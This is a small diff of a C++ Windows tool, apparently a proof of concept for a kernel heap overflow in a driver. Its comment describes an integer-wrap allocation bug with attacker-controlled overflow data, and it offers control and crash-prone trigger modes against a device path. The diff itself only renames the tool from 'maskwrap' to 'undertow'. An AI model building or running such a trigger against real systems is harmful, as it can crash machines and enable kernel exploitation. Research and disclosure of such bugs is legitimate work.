@@ -1,4 +1,4 @@
-// MASKWRAP: MaskSize wraps allocation arithmetic but remains the copy length.
+// UNDERTOW: MaskSize wraps allocation arithmetic but remains the copy length.
 // The 64 KiB tail controls the first portion of the kernel heap overflow.
 #include "../common/intelpro.hpp"
 
@@ -38,7 +38,7 @@ int wmain(int argc, wchar_t** argv) {
     const bool control = argc == 3 && std::wcscmp(argv[1], L"--control") == 0;
     const bool trigger = argc == 3 && std::wcscmp(argv[1], L"--trigger") == 0;
     if (!control && !trigger) {
-        std::puts("usage: maskwrap.exe --control|--trigger <device-path>  (trigger may crash/hang)");
+        std::puts("usage: undertow.exe --control|--trigger <device-path>  (trigger may crash/hang)");
         return 2;
     }
     if (!intelpro::require_medium()) return 3;
